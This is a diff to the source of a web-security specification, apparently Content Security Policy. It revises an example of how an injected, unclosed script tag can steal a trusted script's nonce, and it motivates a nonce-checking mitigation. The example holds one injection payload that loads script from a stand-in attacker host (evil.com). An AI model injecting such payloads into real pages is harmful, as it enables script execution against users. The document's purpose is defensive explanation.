@@ -4748,22 +4748,24 @@ Content-Type: application/reports+json
   example, given an injection point before a <{script}> element:
 
   <pre highlight="html">
-    &lt;p&gt;Hello, [INJECTION POINT]&lt;/p&gt;
-    &lt;script nonce=abc src=/good.js&gt;&lt;/script&gt;
+    &lt;p&gt;Hello, [INJECTION POINT]
+      &lt;script nonce=abc src=/good.js&gt;&lt;/script&gt;
+    &lt;/p&gt;
   </pre>
 
-  If an attacker injects the string "<code>&lt;script src='https://evil.com/evil.js' </code>",
+  If an attacker injects the string "<code>&lt;script src='https://evil.com/evil.js'</code>",
   then the browser will receive the following:
 
   <pre highlight="html">
-    &lt;p&gt;Hello, &lt;script src='https://evil.com/evil.js' &lt;/p&gt;
-    &lt;script nonce=abc src=/good.js&gt;&lt;/script&gt;
+    &lt;p&gt;Hello, &lt;script src='https://evil.com/evil.js'
+      &lt;script nonce=abc src=/good.js&gt;&lt;/script&gt;
+    &lt;/p&gt;
   </pre>
 
-  It will then parse that code, ending up with a <{script}> element with a
-  `src` attribute pointing to a malicious payload, an attribute named `</p>`,
-  an attribute named "<code>&lt;script</code>", a `nonce` attribute, and a
-  second `src` attribute which is helpfully discarded as duplicate by the parser.
+  It will then parse that code, ending up with a <{script}> element with a `src`
+  attribute pointing to a malicious payload, an attribute named
+  "<code>&lt;script</code>", and a `nonce` attribute (while the second `src`
+  attribute is helpfully discarded as duplicate by the parser).
 
   The [[#is-element-nonceable]] algorithm attempts to mitigate this specific
   attack by walking through <{script}> or <{style}> element attributes, looking for the
